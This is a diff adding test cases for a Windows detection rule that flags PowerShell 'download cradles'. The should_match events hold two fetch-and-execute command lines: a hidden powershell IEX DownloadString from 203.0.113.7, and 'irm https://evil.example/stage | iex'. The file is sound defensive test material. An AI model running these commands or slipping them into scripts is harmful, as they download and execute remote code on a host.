@@ -1,0 +1,23 @@
+rule: rules/windows/process_creation/proc_creation_win_powershell_download_cradle.yml
+should_match:
+    - description: WebClient DownloadString piped to IEX
+      event:
+          Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+          OriginalFileName: 'PowerShell.EXE'
+          CommandLine: 'powershell -nop -w hidden -c "IEX(New-Object Net.WebClient).DownloadString(''http://203.0.113.7/a.ps1'')"'
+    - description: PowerShell 7 with irm piped to iex
+      event:
+          Image: 'C:\Program Files\PowerShell\7\pwsh.exe'
+          OriginalFileName: 'pwsh.dll'
+          CommandLine: 'pwsh -c "irm https://evil.example/stage | iex"'
+should_not_match:
+    - description: Download saved to disk, no in-memory execution
+      event:
+          Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+          OriginalFileName: 'PowerShell.EXE'
+          CommandLine: 'powershell Invoke-WebRequest -Uri https://intranet/report.csv -OutFile C:\data\report.csv'
+    - description: Invoke-Expression without any download
+      event:
+          Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+          OriginalFileName: 'PowerShell.EXE'
+          CommandLine: 'powershell -c "Invoke-Expression $env:BUILD_STEP"'
